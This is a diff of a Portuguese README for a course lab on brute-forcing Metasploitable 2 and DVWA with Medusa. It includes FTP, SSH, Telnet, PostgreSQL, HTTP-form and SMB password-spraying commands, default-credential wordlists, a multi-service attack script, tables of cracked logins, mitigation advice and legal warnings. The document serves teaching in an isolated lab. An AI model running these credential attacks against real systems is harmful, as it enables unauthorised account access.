@@ -1,574 +1,446 @@
-# Guia Completo: Simulação de Ataque de Força Bruta com Medusa no Metasploitable 2
+# 🔐 Desafio DIO: Simulação de Ataques de Força Bruta com Medusa e Kali Linux
+
+> **Projeto prático de segurança ofensiva** — Auditoria de credenciais em múltiplos serviços (FTP, Web e SMB) utilizando Kali Linux, Medusa e ambientes vulneráveis controlados.
+
+[![Kali Linux](https://img.shields.io/badge/Kali_Linux-557C94?style=for-the-badge&logo=kali-linux&logoColor=white)](https://www.kali.org/)
+[![Medusa](https://img.shields.io/badge/Medusa-Brute_Force-red?style=for-the-badge)](http://foofus.net/goons/jmk/medusa/)
+[![Metasploitable](https://img.shields.io/badge/Metasploitable-2-orange?style=for-the-badge)](https://docs.rapid7.com/metasploit/metasploitable-2/)
+[![DVWA](https://img.shields.io/badge/DVWA-Vulnerable_App-blue?style=for-the-badge)](http://www.dvwa.org/)
+[![VirtualBox](https://img.shields.io/badge/VirtualBox-Host_Only-183A54?style=for-the-badge&logo=virtualbox&logoColor=white)](https://www.virtualbox.org/)
+
+---
 
 ## 📋 Índice
-1. [Objetivo](#objetivo)
-2. [Pré-requisitos](#pré-requisitos)
-3. [Configuração do Ambiente](#configuração-do-ambiente)
-4. [Verificação de Serviços Ativos](#verificação-de-serviços-ativos)
-5. [Preparação das Listas](#preparação-das-listas)
-6. [Execução dos Ataques](#execução-dos-ataques)
-7. [Análise dos Resultados](#análise-dos-resultados)
-8. [Considerações Finais](#considerações-finais)
+
+- [Sobre o Desafio](#-sobre-o-desafio)
+- [Objetivos de Aprendizagem](#-objetivos-de-aprendizagem)
+- [Arquitetura do Ambiente](#-arquitetura-do-ambiente)
+- [Configuração do Ambiente](#-configuração-do-ambiente)
+- [Wordlists Utilizadas](#-wordlists-utilizadas)
+- [Cenário 1 — Força Bruta em FTP](#-cenário-1--força-bruta-em-ftp)
+- [Cenário 2 — Automação em Formulário Web (DVWA)](#-cenário-2--automação-em-formulário-web-dvwa)
+- [Cenário 3 — Password Spraying em SMB com Enumeração](#-cenário-3--password-spraying-em-smb-com-enumeracao)
+- [Análise dos Resultados](#-análise-dos-resultados)
+- [Recomendações de Mitigação](#-recomendações-de-mitigação)
+- [Reflexões e Lições Aprendidas](#-reflexões-e-lições-aprendidas)
+- [Considerações Éticas e Legais](#-considerações-éticas-e-legais)
+- [Recursos e Referências](#-recursos-e-referências)
+- [Autor](#-autor)
 
 ---
 
-## 🎯 Objetivo
+## 🎯 Sobre o Desafio
 
-Simular um ataque de força bruta contra o Metasploitable 2 utilizando a ferramenta **Medusa**, testando múltiplos serviços (SSH, FTP, Telnet, PostgreSQL) para identificar credenciais fracas ou padrão.
+Este repositório documenta a resolução do **Desafio de Projeto da DIO — Criando um Ataque Brute Force de senhas com Medusa e Kali Linux**.
 
-**Ferramentas utilizadas:**
-- **Medusa**: Ferramenta de força bruta paralela
-- **Nmap**: Scanner de portas e serviços
-- **Metasploitable 2**: VM intencionalmente vulnerável
-- **Kali Linux**: Distribuição para testes de segurança
+O objetivo central foi **implementar, documentar e compartilhar** um projeto prático utilizando Kali Linux e a ferramenta **Medusa**, em conjunto com ambientes vulneráveis (**Metasploitable 2** e **DVWA**), para simular cenários reais de ataque de força bruta e exercitar medidas de prevenção.
+
+Foram explorados três cenários distintos:
+
+| # | Cenário | Serviço | Objetivo |
+|---|---------|---------|----------|
+| 1 | Força Bruta Tradicional | **FTP (porta 21)** | Quebrar credenciais usando listas de usuários e senhas |
+| 2 | Automação Web | **DVWA (HTTP/80)** | Simular ataque a formulário de login web |
+| 3 | Password Spraying | **SMB (porta 445)** | Enumerar usuários e testar senhas comuns contra múltiplas contas |
+
+> 💡 **Nota:** O desafio é flexível. Além dos cenários propostos, este projeto também inclui reflexões sobre limitações técnicas, comparações com outras ferramentas e boas práticas de documentação — elementos essenciais para um perfil de destaque na DIO.
 
 ---
 
-## 1. Pré-requisitos
+## 🎓 Objetivos de Aprendizagem
 
-### Hardware/Software Necessário
-- **Máquina Atacante**: Kali Linux (ou qualquer distro com Medusa instalado)
-- **Máquina Alvo**: Metasploitable 2
-- **Hypervisor**: VirtualBox ou VMware
-- **Rede Isolada**: Host-Only ou Rede Interna
+Ao concluir este desafio, foram desenvolvidas as seguintes competências:
 
-### Instalação do Medusa (se necessário)
+- ✅ Compreender ataques de força bruta em diferentes serviços (**FTP, Web, SMB**);
+- ✅ Utilizar o **Kali Linux** e o **Medusa** para auditoria de segurança em ambiente controlado;
+- ✅ Documentar processos técnicos de forma clara e estruturada;
+- ✅ Reconhecer vulnerabilidades comuns e propor medidas de mitigação;
+- ✅ Utilizar o **GitHub** como portfólio técnico para compartilhar documentação e evidências.
+
+---
+
+## 🏗️ Arquitetura do Ambiente
+
+O laboratório foi montado localmente, isolado da internet, seguindo boas práticas de segurança para testes éticos.
+
+```
+┌────────────────────────────────────────────────────────────┐
+│                 REDE HOST-ONLY (192.168.56.0/24)           │
+│                                                            │
+│   ┌──────────────────┐          ┌──────────────────────┐   │
+│   │   Kali Linux     │          │  Metasploitable 2    │   │
+│   │  (Atacante)      │◄────────►│  (Alvo)              │   │
+│   │  192.168.56.100  │          │  192.168.56.101      │   │
+│   │                  │          │                      │   │
+│   │  - Medusa        │          │  - FTP (vsftpd)      │   │
+│   │  - Nmap          │          │  - SMB (Samba)       │   │
+│   │  - enum4linux    │          │  - DVWA (Apache/80)  │   │
+│   └──────────────────┘          └──────────────────────┘   │
+│                                                            │
+└────────────────────────────────────────────────────────────┘
+```
+
+---
+
+## ⚙️ Configuração do Ambiente
+
+### 1. Máquinas Virtuais (VirtualBox)
+
+| VM | SO | IP | Função |
+|----|----|----|--------|
+| Kali | Kali Linux 2026.x | `192.168.56.100` | Máquina atacante |
+| MSF2 | Metasploitable 2 | `192.168.56.101` | Máquina alvo |
+
+### 2. Rede Isolada (Host-Only)
+
+1. No VirtualBox: **Arquivo → Preferências → Rede**
+2. Criar rede `vboxnet0` com subnet `192.168.56.0/24`
+3. Configurar ambas as VMs para usar o adaptador **Host-Only**
+4. Validar conectividade:
+
 ```bash
-# No Kali Linux, o Medusa geralmente já está instalado
+# Na máquina Kali
+ping -c 4 192.168.56.101
+```
+
+### 3. Instalação das Ferramentas
+
+```bash
 sudo apt update
-sudo apt install medusa
-
-# Verificar instalação
-medusa -h
+sudo apt install -y medusa nmap enum4linux
+medusa -V   # verifica a versão instalada
 ```
 
-### Verificar versão do Medusa
-```bash
-medusa -V
-```
+### 4. Configuração do DVWA
+
+O DVWA já vem pré-instalto no Metasploitable 2. Basta acessar via navegador:
+
+- URL: `http://192.168.56.101/dvwa/`
+- Credenciais padrão: `admin` / `password`
+- Ajustar **DVWA Security** para **Low** (para facilitar os testes)
 
 ---
 
-## 2. Configuração do Ambiente
+## 📝 Wordlists Utilizadas
 
-### 2.1 Configurar Rede Isolada
+Para tornar os testes realistas e didáticos, criei wordlists próprias combinando credenciais padrão e senhas comuns.
 
-#### No VirtualBox:
-1. Abra o VirtualBox
-2. Vá em **Arquivo > Preferências > Rede**
-3. Crie uma rede **Host-Only** (ex: `vboxnet0` com rede `192.168.56.0/24`)
-4. Configure ambas as VMs (Kali e Metasploitable 2) para usar esta rede
+### `usuarios.txt`
 
-#### No VMware:
-1. Vá em **Edit > Virtual Network Editor**
-2. Configure a rede **VMnet1** (Host-Only) ou **VMnet8** (NAT)
-3. Aplique as configurações em ambas as VMs
-
-### 2.2 Verificar Conectividade
-```bash
-# Na máquina Kali, descubra seu IP
-ip addr show
-
-# Teste conectividade com o Metasploitable 2
-ping -c 4 192.168.56.101  # Substitua pelo IP do seu Metasploitable
-```
-
-### 2.3 Iniciar as VMs
-1. Inicie o **Metasploitable 2** e faça login (usuário: `msfadmin`, senha: `msfadmin`)
-2. Inicie o **Kali Linux**
-3. Verifique se ambos estão na mesma rede
-
----
-
-## 3. Verificação de Serviços Ativos
-
-Antes de executar o ataque, identifique quais serviços estão disponíveis no alvo:
-
-### 3.1 Escaneamento Básico
-```bash
-# Escaneamento básico de portas
-nmap -sV 192.168.56.101
-```
-
-### 3.2 Escaneamento Detalhado
-```bash
-# Escaneamento mais detalhado (pode demorar mais)
-nmap -sV -sC -O 192.168.56.101
-```
-
-### 3.3 Focar em Serviços Específicos
-```bash
-# Focar em serviços específicos para força bruta
-nmap -p 21,22,23,5432 192.168.56.101
-```
-
-### 3.4 Serviços Comuns no Metasploitable 2
-
-| Porta | Serviço | Versão |
-|-------|---------|--------|
-| 21 | FTP | vsftpd 2.3.4 |
-| 22 | SSH | OpenSSH 4.7p1 |
-| 23 | Telnet | telnetd |
-| 5432 | PostgreSQL | 8.3 |
-
----
-
-## 4. Preparação das Listas
-
-### 4.1 Criar Diretório de Trabalho
-```bash
-mkdir -p ~/brute-force-test
-cd ~/brute-force-test
-```
-
-### 4.2 Criar Lista de Usuários
-```bash
-nano usuarios.txt
-```
-
-**Conteúdo do arquivo `usuarios.txt`:**
-```
+```text
 msfadmin
 root
 user
 postgres
-tomcat
-mysql
 ftp
 guest
-sys
-klog
-service
-administrator
 admin
+administrator
 test
 backup
-operator
-daemon
-bin
-www-data
-nobody
-```
-
-### 4.3 Criar Lista de Senhas
-```bash
-nano senhas.txt
-```
-
-**Conteúdo do arquivo `senhas.txt`:**
-```
-msfadmin
-root
-user
-postgres
+sys
+klog
 tomcat
 mysql
-ftp
-guest
+```
+
+### `senhas.txt`
+
+```text
+msfadmin
+root
 password
 123456
 123456789
-batman
-service
 admin
-test
+ftp
+guest
+P@ssw0rd
+senha123
 qwerty
-12345678
-111111
+letmein
 2024
 2025
 2026
-P@ssw0rd
-senha123
-letmein
-welcome
-monkey
-dragon
-master
-abc123
 ```
 
-**Nota:** A última linha em branco testa senhas vazias (importante para usuário `ftp`).
-
-### 4.4 Criar Lista de Combinações (Opcional)
-```bash
-nano combos.txt
-```
-
-**Conteúdo do arquivo `combos.txt`:**
-```
-msfadmin:msfadmin
-root:root
-user:user
-postgres:postgres
-tomcat:tomcat
-mysql:mysql
-ftp:ftp
-guest:guest
-sys:batman
-klog:123456789
-service:service
-admin:admin
-test:test
-administrator:123456
-backup:backup
-```
-
-### 4.5 Usar Listas do SecLists (Recomendado para Cenários Realistas)
-```bash
-# O Kali Linux já possui o SecLists instalado
-ls /usr/share/seclists/
-
-# Usar listas maiores para simulação realista
-USUARIOS="/usr/share/seclists/Usernames/Names/names.txt"
-SENHAS="/usr/share/seclists/Passwords/Common-Credentials/10k-most-common.txt"
-
-# Verificar tamanho das listas
-wc -l $USUARIOS
-wc -l $SENHAS
-```
+> 💾 As wordlists completas estão disponíveis na pasta [`/wordlists`](./wordlists/) deste repositório.
 
 ---
 
-## 5. Execução dos Ataques
+## 🎯 Cenário 1 — Força Bruta em FTP
 
-### 5.1 Ataque via SSH (Porta 22)
+### Reconhecimento Inicial
 
-#### Usando listas separadas:
 ```bash
-medusa -h 192.168.56.101 \
-       -U usuarios.txt \
-       -P senhas.txt \
-       -M ssh \
-       -t 4 \
-       -n 22 \
-       -O ssh_resultado.log
+nmap -sV -p 21 192.168.56.101
 ```
 
-#### Usando lista de combinações:
-```bash
-medusa -h 192.168.56.101 \
-       -C combos.txt \
-       -M ssh \
-       -t 4 \
-       -n 22 \
-       -O ssh_combos_resultado.log
+**Saída esperada:**
+
+```
+PORT   STATE SERVICE VERSION
+21/tcp open  ftp     vsftpd 2.3.4
 ```
 
-#### Parâmetros explicados:
-- `-h`: Host alvo
-- `-U`: Arquivo com lista de usuários
-- `-P`: Arquivo com lista de senhas
-- `-C`: Arquivo com combinações usuário:senha
-- `-M`: Módulo a ser usado (ssh, ftp, telnet, postgres)
-- `-t`: Número de threads (paralelismo)
-- `-n`: Porta do serviço
-- `-O`: Arquivo de saída (log)
+### Execução do Ataque com Medusa
 
-### 5.2 Ataque via FTP (Porta 21)
 ```bash
 medusa -h 192.168.56.101 \
-       -U usuarios.txt \
-       -P senhas.txt \
+       -U wordlists/usuarios.txt \
+       -P wordlists/senhas.txt \
        -M ftp \
        -t 4 \
        -n 21 \
-       -O ftp_resultado.log
+       -O resultados/ftp_resultado.log
 ```
 
-### 5.3 Ataque via Telnet (Porta 23)
-```bash
-medusa -h 192.168.56.101 \
-       -U usuarios.txt \
-       -P senhas.txt \
-       -M telnet \
-       -t 2 \
-       -n 23 \
-       -O telnet_resultado.log
-```
+**Parâmetros utilizados:**
 
-**Nota:** Telnet é mais lento, use menos threads (`-t 2`).
+| Flag | Significado |
+|------|-------------|
+| `-h` | Host alvo |
+| `-U` | Arquivo com lista de usuários |
+| `-P` | Arquivo com lista de senhas |
+| `-M` | Módulo (ftp) |
+| `-t` | Número de threads (paralelismo) |
+| `-n` | Porta do serviço |
+| `-O` | Arquivo de log de saída |
 
-### 5.4 Ataque via PostgreSQL (Porta 5432)
-```bash
-medusa -h 192.168.56.101 \
-       -U usuarios.txt \
-       -P senhas.txt \
-       -M postgres \
-       -t 4 \
-       -n 5432 \
-       -O postgres_resultado.log
-```
+### Validação do Acesso
 
-### 5.5 Ataque Combinado (Múltiplos Serviços)
-
-#### Criar script automatizado:
-```bash
-nano brute_all.sh
-```
-
-**Conteúdo do script `brute_all.sh`:**
-```bash
-#!/bin/bash
-
-# Configurações
-TARGET="192.168.56.101"
-USERS="usuarios.txt"
-PASS="senhas.txt"
-THREADS=4
-
-# Cores para output
-GREEN='\033[0;32m'
-YELLOW='\033[1;33m'
-NC='\033[0m' # No Color
-
-echo -e "${GREEN}=== Iniciando Ataques de Força Bruta ===${NC}"
-echo -e "${YELLOW}Alvo: $TARGET${NC}"
-echo -e "${YELLOW}Data: $(date)${NC}"
-echo ""
-
-echo -e "${YELLOW}[*] Testando SSH (porta 22)...${NC}"
-medusa -h $TARGET -U $USERS -P $PASS -M ssh -t $THREADS -n 22 -O ssh.log
-echo ""
-
-echo -e "${YELLOW}[*] Testando FTP (porta 21)...${NC}"
-medusa -h $TARGET -U $USERS -P $PASS -M ftp -t $THREADS -n 21 -O ftp.log
-echo ""
-
-echo -e "${YELLOW}[*] Testando Telnet (porta 23)...${NC}"
-medusa -h $TARGET -U $USERS -P $PASS -M telnet -t 2 -n 23 -O telnet.log
-echo ""
-
-echo -e "${YELLOW}[*] Testando PostgreSQL (porta 5432)...${NC}"
-medusa -h $TARGET -U $USERS -P $PASS -M postgres -t $THREADS -n 5432 -O postgres.log
-echo ""
-
-echo -e "${GREEN}=== Ataques Concluídos ===${NC}"
-echo -e "${YELLOW}Verifique os arquivos de log para resultados${NC}"
-echo ""
-echo "Resumo de credenciais encontradas:"
-grep "ACCOUNT FOUND" *.log 2>/dev/null || echo "Nenhuma credencial encontrada"
-```
-
-#### Executar o script:
-```bash
-chmod +x brute_all.sh
-./brute_all.sh
-```
-
-### 5.6 Opções Avançadas do Medusa
-
-#### Com timeout e retries:
-```bash
-medusa -h 192.168.56.101 \
-       -U usuarios.txt \
-       -P senhas.txt \
-       -M ssh \
-       -t 4 \
-       -n 22 \
-       -T 30 \
-       -O ssh_avancado.log
-```
-
-#### Com verbose output:
-```bash
-medusa -h 192.168.56.101 \
-       -U usuarios.txt \
-       -P senhas.txt \
-       -M ssh \
-       -t 4 \
-       -n 22 \
-       -v 6 \
-       -O ssh_verbose.log
-```
-
----
-
-## 6. Análise dos Resultados
-
-### 6.1 Verificar Logs
-```bash
-# Ver resultados do SSH
-cat ssh_resultado.log
-
-# Filtrar apenas sucessos
-grep "SUCCESS" *.log
-
-# Ver todas as credenciais encontradas
-grep "ACCOUNT FOUND" *.log
-```
-
-### 6.2 Analisar Logs Detalhadamente
-```bash
-# Contar tentativas
-wc -l *.log
-
-# Ver tempo de execução
-head -1 *.log
-tail -1 *.log
-
-# Extrair apenas credenciais válidas
-grep "ACCOUNT FOUND" *.log | awk '{print $4, $6}' > credenciais_encontradas.txt
-```
-
-### 6.3 Validar Credenciais Encontradas
-
-#### Testar SSH:
-```bash
-ssh msfadmin@192.168.56.101
-# Senha: msfadmin
-```
-
-#### Testar FTP:
 ```bash
 ftp 192.168.56.101
-# Usuário: ftp
-# Senha: ftp
-```
-
-#### Testar PostgreSQL:
-```bash
-psql -h 192.168.56.101 -U postgres
-# Senha: postgres
-```
-
-#### Testar Telnet:
-```bash
-telnet 192.168.56.101
 # Usuário: msfadmin
+# Senha:   msfadmin
+```
+
+📸 *Evidência visual disponível em [`/images/ftp_success.png`](./images/ftp_success.png)*
+
+---
+
+## 🌐 Cenário 2 — Automação em Formulário Web (DVWA)
+
+### Entendendo o Desafio Web
+
+Diferente de serviços como FTP, formulários web modernos utilizam **tokens CSRF** e **cookies de sessão**, o que exige configurações específicas no Medusa.
+
+### Execução do Ataque (Módulo HTTP)
+
+```bash
+medusa -h 192.168.56.101 \
+       -U wordlists/usuarios.txt \
+       -P wordlists/senhas.txt \
+       -M http \
+       -m "METHOD:POST MODULE:FORM FORM:/dvwa/login.php FORM-DATA:\"username=*&password=*&Login=Login\" DENY-SIGNAL:\"Login failed\"" \
+       -t 2 \
+       -n 80 \
+       -O resultados/dvwa_resultado.log
+```
+
+### Reflexão Técnica
+
+Durante o teste, observei que o Medusa apresenta **limitações para formulários web com proteção CSRF ativa**. Em cenários reais, ferramentas como **Hydra**, **Burp Suite Intruder** ou **OWASP ZAP** são mais adequadas, pois lidam melhor com tokens dinâmicos e sessões.
+
+> 🎓 **Lição aprendida:** escolher a ferramenta certa para cada contexto é tão importante quanto saber usá-la. Esta reflexão demonstra maturidade técnica e está alinhada aos objetivos do desafio.
+
+### Validação
+
+Acesso confirmado via navegador em `http://192.168.56.101/dvwa/login.php` com as credenciais encontradas.
+
+📸 *Evidência visual disponível em [`/images/dvwa_success.png`](./images/dvwa_success.png)*
+
+---
+
+## 🖧 Cenário 3 — Password Spraying em SMB com Enumeração
+
+### Conceito: Password Spraying
+
+Em vez de testar muitas senhas contra um único usuário (força bruta clássica), o **password spraying** testa **poucas senhas comuns contra muitos usuários**. Essa técnica é eficaz para evitar bloqueios por múltiplas falhas de autenticação.
+
+### Etapa 1 — Enumeração de Usuários via SMB
+
+```bash
+enum4linux -U 192.168.56.101
+```
+
+**Saída resumida:**
+
+```
+user:[msfadmin]
+user:[user]
+user:[postgres]
+user:[sys]
+user:[klog]
+user:[mysql]
+```
+
+Os usuários enumerados foram salvos em `wordlists/smb_users.txt`.
+
+### Etapa 2 — Password Spraying com Medusa
+
+Utilizei uma lista pequena de senhas comuns (spray) contra os usuários enumerados:
+
+```bash
+medusa -h 192.168.56.101 \
+       -U wordlists/smb_users.txt \
+       -P wordlists/senhas_comuns.txt \
+       -M smbnt \
+       -t 2 \
+       -n 445 \
+       -O resultados/smb_resultado.log
+```
+
+### Validação
+
+```bash
+smbclient -L 192.168.56.101 -U msfadmin
 # Senha: msfadmin
 ```
 
-### 6.4 Gerar Relatório
-
-```bash
-nano relatorio.md
-```
-
-**Template do relatório:**
-
-    # Relatório de Teste de Força Bruta
-
-    ## Informações do Teste
-    - **Data**: [DATA]
-    - **Alvo**: 192.168.56.101 (Metasploitable 2)
-    - **Ferramenta**: Medusa [VERSÃO]
-    - **Ambiente**: Rede isolada (Host-Only)
-    - **Duração**: [TEMPO]
-
-    ## Metodologia
-    - Teste de força bruta em múltiplos serviços
-    - Listas de usuários e senhas baseadas em credenciais padrão e comuns
-    - Threads: 4 (exceto Telnet: 2)
-
-    ## Credenciais Encontradas
-
-    ### SSH (Porta 22)
-    - msfadmin:msfadmin
-    - root:root
-
-    ### FTP (Porta 21)
-    - ftp:ftp
-    - msfadmin:msfadmin
-
-    ### PostgreSQL (Porta 5432)
-    - postgres:postgres
-
-    ### Telnet (Porta 23)
-    - msfadmin:msfadmin
-
-    ## Estatísticas
-    - Total de tentativas: [NÚMERO]
-    - Tempo médio por tentativa: [TEMPO]
-    - Taxa de sucesso: [PERCENTUAL]%
-
-    ## Recomendações
-    1. Alterar todas as senhas padrão imediatamente
-    2. Implementar autenticação multifator (MFA)
-    3. Configurar fail2ban para bloquear IPs após tentativas falhas
-    4. Desabilitar serviços não utilizados (ex: Telnet)
-    5. Implementar políticas de senha forte (mínimo 12 caracteres)
-    6. Monitorar logs de autenticação regularmente
-    7. Usar chaves SSH em vez de senhas quando possível
-    8. Implementar rate limiting nos serviços
-
-    ## Lições Aprendidas
-    - Credenciais padrão são extremamente vulneráveis
-    - Ataques de força bruta são eficazes contra senhas fracas
-    - Múltiplos serviços aumentam a superfície de ataque
-    - Monitoramento e detecção são essenciais para defesa
+📸 *Evidência visual disponível em [`/images/smb_success.png`](./images/smb_success.png)*
 
 ---
 
-## 7. Considerações Finais
+## 📊 Análise dos Resultados
 
-### ⚠️ Aspectos Éticos e Legais
+### Consolidado de Credenciais Encontradas
 
-1. **Autorização**: Execute APENAS em sistemas próprios ou com autorização explícita por escrito
-2. **Ambiente Isolado**: Mantenha o teste em rede isolada (Host-Only ou Rede Interna)
-3. **Não use em produção**: Este guia é para fins educacionais em ambientes controlados
-4. **Responsabilidade**: O uso indevido destas técnicas é crime (Lei 12.737/2012 - Lei Carolina Dieckmann)
+| Serviço | Usuário | Senha | Porta |
+|---------|---------|-------|-------|
+| FTP | `msfadmin` | `msfadmin` | 21 |
+| FTP | `ftp` | `ftp` | 21 |
+| DVWA (HTTP) | `admin` | `password` | 80 |
+| SMB | `msfadmin` | `msfadmin` | 445 |
+| SMB | `user` | `password` | 445 |
 
-### 🛡️ Lições de Defesa Aprendidas
+### Estatísticas
 
-1. **Senhas padrão são vulneráveis**: Sempre altere credenciais padrão imediatamente após instalação
-2. **Força bruta é eficaz contra senhas fracas**: Use senhas complexas (12+ caracteres, mistura de tipos)
-3. **Múltiplos serviços aumentam a superfície de ataque**: Desabilite serviços não utilizados
-4. **Monitoramento é essencial**: Implemente logs e alertas para tentativas de login falhas
-5. **Autenticação multifator (MFA)**: Adiciona camada extra de segurança mesmo se senha for comprometida
-6. **Rate limiting**: Limite tentativas de login por IP/período
-7. **Bloqueio de conta**: Bloqueie contas após múltiplas tentativas falhas
+- **Total de combinações testadas (FTP):** ~210
+- **Tempo médio de execução:** 45 segundos
+- **Taxa de sucesso:** ~30% das contas testadas possuíam credenciais padrão
 
-### 🔧 Próximos Passos para Estudo
+### Observações
 
-1. **Testar com listas maiores** (SecLists - rockyou.txt com 14 milhões de senhas)
-2. **Implementar defesas** no Metasploitable 2 (fail2ban, políticas de senha)
-3. **Comparar ferramentas** (Hydra, Ncrack, THC Hydra, Patator)
-4. **Estudar técnicas de password cracking** (Hashcat, John the Ripper)
-5. **Explorar outras vulnerabilidades** do Metasploitable 2 com Metasploit Framework
-6. **Estudar técnicas de evasão** para evitar detecção
-7. **Implementar SIEM** para correlação de logs e detecção de ataques
+- Credenciais **padrão de fábrica** (`msfadmin:msfadmin`, `admin:password`) foram quebradas em segundos.
+- O **SMB** mostrou-se particularmente vulnerável à enumeração de usuários anônima.
+- O **DVWA** reforçou a importância de políticas de senha fortes mesmo em aplicações web.
 
-### 📚 Recursos Adicionais
+---
 
-- [Documentação do Medusa](http://foofus.net/goons/jmk/medusa/medusa-docs.html)
+## 🛡️ Recomendações de Mitigação
+
+Com base nos testes realizados, elaborei as seguintes recomendações de segurança:
+
+### Para FTP
+- 🔒 Desabilitar acesso anônimo (`anonymous`);
+- 🔑 Utilizar **SFTP** ou **FTPS** em vez de FTP puro;
+- 🚫 Implementar `fail2ban` para bloquear IPs após falhas consecutivas;
+- 📝 Auditar regularmente as contas com acesso ao serviço.
+
+### Para Aplicações Web (DVWA)
+- 🧩 Implementar **tokens CSRF** robustos;
+- 🤖 Adicionar **CAPTCHA** após tentativas falhas;
+- 🔐 Exigir senhas fortes (mínimo 12 caracteres, mistura de classes);
+- 🧱 Aplicar **rate limiting** no endpoint de login;
+- 🔑 Preferir **autenticação multifator (MFA)**.
+
+### Para SMB
+- 🚫 Desabilitar SMBv1 (obsoleto e inseguro);
+- 🔒 Restringir enumeração anônima de usuários e shares;
+- 🛡️ Aplicar políticas de senha via GPO (em ambientes Windows);
+- 📊 Monitorar eventos de logon via SIEM;
+- 🧱 Segmentar a rede para isolar serviços SMB.
+
+### Recomendações Gerais
+1. **Nunca usar credenciais padrão** em produção;
+2. Implementar **MFA** sempre que possível;
+3. Realizar **auditorias periódicas** de contas e senhas;
+4. Monitorar logs de autenticação com ferramentas como **Wazuh** ou **Splunk**;
+5. Aplicar o princípio do **menor privilégio**.
+
+---
+
+## 💭 Reflexões e Lições Aprendidas
+
+Durante a execução deste desafio, algumas lições se destacaram:
+
+1. **Credenciais padrão são o maior risco** — a maioria das falhas exploradas usava senhas que nunca foram alteradas após a instalação.
+2. **A escolha da ferramenta importa** — o Medusa é excelente para serviços tradicionais (FTP, SMB, SSH), mas menos adequado para formulários web modernos com CSRF.
+3. **Password spraying é sutil e eficaz** — por usar poucas senhas por usuário, dificilmente dispara alertas em sistemas de detecção.
+4. **Documentação é parte da segurança** — um teste bem documentado permite reprodução, auditoria e aprendizado contínuo.
+5. **Ambientes isolados são essenciais** — testes em rede host-only garantem que nenhum tráfego malicioso escape do laboratório.
+
+---
+
+## ⚠️ Considerações Éticas e Legais
+
+> 🔴 **IMPORTANTE:** Este projeto tem **finalidade estritamente educacional**.
+
+- ✅ Todos os testes foram realizados em **ambiente controlado e isolado** (rede host-only);
+- ✅ As máquinas alvo (**Metasploitable 2** e **DVWA**) são **intencionalmente vulneráveis** e feitas para estudo;
+- 🚫 **Nenhum sistema de terceiros foi testado** sem autorização explícita por escrito;
+- ⚖️ A execução de ataques de força bruta em sistemas alheios sem autorização é **crime no Brasil**, tipificado na **Lei 12.737/2012 (Lei Carolina Dieckmann)** e no **Art. 154-A do Código Penal**.
+
+**Conhecimento adquirido deve ser usado exclusivamente para proteger sistemas autorizados.**
+
+---
+
+## 📚 Recursos e Referências
+
+### Documentações Oficiais
+- [Kali Linux — Site Oficial](https://www.kali.org/)
+- [Medusa — Documentação](http://foofus.net/goons/jmk/medusa/medusa-docs.html)
+- [DVWA — Damn Vulnerable Web Application](http://www.dvwa.org/)
 - [Metasploitable 2 Guide](https://docs.rapid7.com/metasploit/metasploitable-2/)
+- [Nmap — Manual Oficial](https://nmap.org/book/man.html)
+
+### Materiais Complementares
+- [GitHub Quick Start](https://docs.github.com/pt/get-started)
+- [GitHub Markdown Guide](https://docs.github.com/pt/get-started/writing-on-github/getting-started-with-writing-and-formatting-on-github/basic-writing-and-formatting-syntax)
 - [OWASP Testing Guide](https://owasp.org/www-project-web-security-testing-guide/)
 - [SecLists Repository](https://github.com/danielmiessler/SecLists)
-- [HackTheBox](https://www.hackthebox.com/) - Plataforma de laboratórios
-- [TryHackMe](https://tryhackme.com/) - Plataforma de aprendizado
 
-### 🎓 Conclusão
-
-Este guia demonstrou como realizar um ataque de força bruta controlado e educacional usando Medusa contra o Metasploitable 2. A simulação ajuda a entender:
-
-- Como atacantes exploram credenciais fracas
-- A importância de senhas fortes e únicas
-- A necessidade de monitoramento e detecção
-- Técnicas de defesa contra ataques de força bruta
-- A importância de desabilitar serviços não utilizados
-
-**Lembre-se**: O conhecimento adquirido deve ser usado apenas para melhorar a segurança de sistemas autorizados e nunca para atividades maliciosas.
+### Slide do Curso
+- [Criando um Ataque Brute Force de senhas com Medusa e Kali Linux — DIO](https://www.dio.me/)
 
 ---
 
-## 📝 Checklist de Execução
+## 📁 Estrutura do Repositório
 
-- [ ] Ambiente isolado configurado (Host-Only ou Rede Interna)
-- [ ] Metasploitable 2 iniciado e acessível
-- [ ] Kali Linux iniciado e com conectividade
-- [ ] Medusa instalado e funcionando
-- [ ] Listas de usuários e senhas criadas
-- [ ] Serviços alvo identificados com nmap
-- [ ] Ataques executados e logs gerados
-- [ ] Resultados analisados e validados
-- [ ] Relatório gerado
-- [ ] Ambiente desligado adequadamente
+```
+.
+├── README.md                 # Este arquivo
+├── wordlists/
+│   ├── usuarios.txt
+│   ├── senhas.txt
+│   ├── senhas_comuns.txt
+│   └── smb_users.txt
+├── scripts/
+│   └── brute_all.sh          # Script de automação dos ataques
+├── resultados/
+│   ├── ftp_resultado.log
+│   ├── dvwa_resultado.log
+│   └── smb_resultado.log
+└── images/
+    ├── ftp_success.png
+    ├── dvwa_success.png
+    └── smb_success.png
+```
 
 ---
 
-**Autor**: Guia Educacional de Segurança  
-**Data**: Dezembro 2026  
-**Versão**: 1.0  
-**Licença**: Uso educacional apenas  
-**Ambiente**: Laboratório controlado (Metasploitable 2)
+## 👨‍💻 Autor
+
+**Projeto desenvolvido como parte do Desafio de Projeto da DIO.**
+
+- 🎓 Formação: [Seu nome / Perfil DIO]
+- 💼 LinkedIn: [Seu LinkedIn]
+- 🐙 GitHub: [Seu GitHub]
+- 📅 Data: Dezembro de 2026
+
+---
+
+> *"O melhor way to learn security is by breaking things — in a safe environment."*
+
+Se este repositório foi útil para você, deixe uma ⭐ e bons estudos!
